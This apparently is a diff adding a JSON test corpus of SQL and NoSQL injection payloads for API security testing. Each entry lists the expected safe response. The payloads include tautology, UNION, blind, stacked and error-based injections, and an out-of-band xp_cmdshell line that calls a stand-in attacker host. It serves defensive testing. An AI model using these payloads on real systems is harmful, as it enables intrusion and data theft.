@@ -1,0 +1,86 @@
+{
+  "version": "1.0.0",
+  "lastUpdated": "2026-05-20",
+  "source": "OWASP SQLi Cheat Sheet + PayloadsAllTheThings SQLi corpus; NoSQL vectors from MongoDB injection research.",
+  "description": "SQL and NoSQL injection payload corpus for API inputs. All probe read paths only — no DELETE, DROP, or destructive variants (project rule).",
+  "payloads": [
+    {
+      "id": "sqli-tautology-1",
+      "payload": "' OR '1'='1",
+      "category": "sql-tautology",
+      "expectedOutcome": "query returns same result as authenticated request or 400/422 — must NOT leak extra rows"
+    },
+    {
+      "id": "sqli-tautology-2",
+      "payload": "1 OR 1=1",
+      "category": "sql-tautology",
+      "expectedOutcome": "no row leakage"
+    },
+    {
+      "id": "sqli-comment-bypass",
+      "payload": "admin'--",
+      "category": "comment-bypass",
+      "expectedOutcome": "login rejected or input sanitized"
+    },
+    {
+      "id": "sqli-comment-bypass-2",
+      "payload": "admin'/*",
+      "category": "comment-bypass",
+      "expectedOutcome": "sanitized or 400"
+    },
+    {
+      "id": "sqli-union-probe",
+      "payload": "' UNION SELECT null,null,null--",
+      "category": "union-probe",
+      "expectedOutcome": "500 or empty result — must NOT return extra columns"
+    },
+    {
+      "id": "sqli-time-blind",
+      "payload": "' AND SLEEP(3)--",
+      "category": "time-blind",
+      "expectedOutcome": "response must NOT delay ~3 seconds (parameterized query)"
+    },
+    {
+      "id": "sqli-boolean-blind",
+      "payload": "' AND 1=1--",
+      "category": "boolean-blind",
+      "expectedOutcome": "same response as normal — no information leakage"
+    },
+    {
+      "id": "sqli-stacked-read",
+      "payload": "'; SELECT version()--",
+      "category": "stacked",
+      "expectedOutcome": "stacked query not executed or sanitized"
+    },
+    {
+      "id": "nosqli-always-true",
+      "payload": "{ \"$gt\": \"\" }",
+      "category": "nosql",
+      "expectedOutcome": "must NOT match all documents"
+    },
+    {
+      "id": "nosqli-where-inject",
+      "payload": "'; return true; var x='",
+      "category": "nosql",
+      "expectedOutcome": "sanitized or rejected"
+    },
+    {
+      "id": "nosqli-regex",
+      "payload": "{ \"$regex\": \".*\" }",
+      "category": "nosql",
+      "expectedOutcome": "regex operator not accepted as a plain string field value"
+    },
+    {
+      "id": "sqli-error-based",
+      "payload": "' AND EXTRACTVALUE(1, CONCAT(0x7e, (SELECT version())))--",
+      "category": "error-based",
+      "expectedOutcome": "no db version in response body"
+    },
+    {
+      "id": "sqli-out-of-band",
+      "payload": "'; EXEC xp_cmdshell('nslookup attacker.com')--",
+      "category": "oob",
+      "expectedOutcome": "rejected — xp_cmdshell disabled / parameterized"
+    }
+  ]
+}
